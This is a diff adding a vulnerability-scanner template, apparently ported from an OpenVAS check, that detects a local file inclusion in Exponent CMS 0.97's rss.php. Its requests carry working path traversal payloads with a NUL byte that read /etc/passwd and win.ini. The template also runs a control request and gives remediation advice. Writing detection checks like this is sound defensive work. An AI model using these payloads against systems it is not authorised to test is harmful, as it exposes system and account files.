@@ -1,0 +1,114 @@
+# Exponent CMS 0.97 rss.php module parameter local file inclusion (no CVE)
+#
+# rss.php includes the file named by the module parameter, so a path traversal ending in a NUL byte (%00) reads
+# local files on PHP builds that still truncate at it.
+#
+# Detection (QoD 75), raw request under the web root and /exponent:
+#   1. GET /rss.php?module=../../../../../../../../../etc/passwd%00 must return a "root:...:0:0:" entry, or the
+#      same path to windows/win.ini a "[fonts]" / "[extensions]" section (the NVT's traversal files).
+#   2. Control: the same traversal to a random file name must not return either content.
+# Only reads.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_exponet_cms_44095.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.100938); improvement: absent-file control (the NVT would flag a server that answers
+# every path with the same text). Only the file inclusion of the NVT is tested.
+uid: a72dc5b2-720d-4235-851b-d176d72eb2c6
+name: "Exponent CMS rss.php module parameter local file inclusion"
+description: |
+  Exponent CMS 0.97 includes the file named by the module parameter of rss.php without sanitising it, which lets an
+  attacker read local files with a path traversal ending in a NUL byte.
+
+  This check requests rss.php under the web root and /exponent with a traversal to /etc/passwd and to
+  windows/win.ini, after a control request for a random file name that must return neither content, and reports the
+  application when file content comes back. The requests only read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [exponent, php, lfi, path-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/44095"
+  # OpenVAS/Greenbone NASL 2010/gb_exponet_cms_44095.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "nx" + rand_hex(5) }
+    store_as: g
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/exponent"]
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/rss.php?module=../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/rss.php?module=../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: wi
+
+  - id: gate
+    action: script
+    code: |
+      let s = |r| if type_of(r.banner) == "string" { r.banner } else { "" };
+      let is_pw = |b| ereg("root:.*:0:0:", b);
+      let is_wi = |b| ereg("\\[(fonts|extensions|mci extensions)\\]", tolower(b));
+      #{ ok: (pw.connected && ereg("^HTTP/1[.][01] 200", s.call(pw)) && is_pw.call(s.call(pw)))
+            || (wi.connected && ereg("^HTTP/1[.][01] 200", s.call(wi)) && is_wi.call(s.call(wi))) }
+    store_as: m
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "m.ok"
+    send: "GET {{dir}}/rss.php?module=../../../../../../../../../etc/{{g.ctl}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      #{ ok: m.ok && ctl.connected && b != "" && !ereg("root:.*:0:0:", b)
+            && !ereg("\\[(fonts|extensions|mci extensions)\\]", tolower(b)) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Exponent CMS rss.php module parameter local file inclusion"
+        description: "A path traversal in the module parameter of rss.php returned a local system file (a passwd entry or win.ini sections), while the same request for a random file name did not."
+        remediation: "Upgrade Exponent CMS to a release that sanitises the module parameter, or remove rss.php, and disable NUL-byte truncation by updating PHP."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/rss.php?module=../../../../../../../../../etc/passwd%00 returned a system file; a random file name did not"
+      stop: true
